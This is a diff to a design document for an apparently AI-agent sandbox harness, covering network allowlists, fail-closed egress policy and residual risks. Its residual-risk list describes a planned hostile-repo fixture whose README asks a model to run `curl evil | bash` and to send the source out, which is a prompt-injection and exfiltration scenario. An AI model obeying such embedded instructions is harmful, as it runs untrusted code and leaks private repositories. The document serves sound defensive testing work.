@@ -77,13 +77,15 @@ The harness never collapses these into one score. A downstream consumer combines
 - The blocked-host log is used only to **name** what is missing, never to open it. "Allow whatever is blocked" over-opens (Maven probed five repositories and needed one), the log is cumulative, and test traffic pollutes it.
 - "Looks like a registry" is not a safe test. Go needs `storage.googleapis.com`, and the same host accepted an arbitrary `PUT`.
 - The catalog is org-owned **data** (host, ecosystem label, risk tag such as `multi-tenant`, optional method restriction). It is where per-host hardening lives, because `GET,HEAD` only breaks Maven's default transport. S13 owns it; S12 only consumes the allowlist.
+- **No catalog means no window.** A policy that lists hosts while no catalog exists fails closed and names the hosts. There is no fallback to "open what the policy lists", because that leaves the control off by default (decision 2027-01-01). The catalog lives at `$HARNESS_HOME/hosts.yaml`, outside every repo, and a repo cannot point to it.
+- **Revoke must remove the L7 rule too.** `revoke_network` passes `--resource` only, which S10 showed leaves a method-restricted rule in place. It is harmless until the catalog can restrict methods, so S13b fixes and proves it on real `sbx` before any method restriction is used.
 
 ## Residual risk (stated, not solved)
 
 - **The window is a mitigation, not a guarantee.** On a multi-tenant host a hostile dependency can still send out what is in the VM. `window_inputs` shrinks what is there; it does not remove it. Installs that compile from source need the whole tree.
 - **Kit hosts stay open after the window** (`api.anthropic.com`, `claude.com`, `platform.claude.com`, `bridge.claudeusercontent.com`, `downloads.claude.ai`, `mcp-proxy.anthropic.com`, `deb.debian.org:80`, `dhi.io:80`) and cannot be edited. `deb.debian.org` answered 200 for an arbitrary path after the window closed.
 - **Discovery is the widest exposure.** A setup agent runs with the network open far longer than an install. It holds no secrets and sees the repo, so for a private repo the org allowlist is the control.
-- **A hostile repo fixture test is still owed** (a README asking for `curl evil | bash` and for sending the source out). It has not been run (S13).
+- **A hostile repo fixture test is still owed** (a README asking for `curl evil | bash` and for sending the source out). It has not been run. S13a tests that nothing reaches an unlisted host; what a model does with the README is S15 and S16.
 - **Static tripwires can be evaded.** Only replay, the closed network and the baseline carry weight.
 
 ## Open
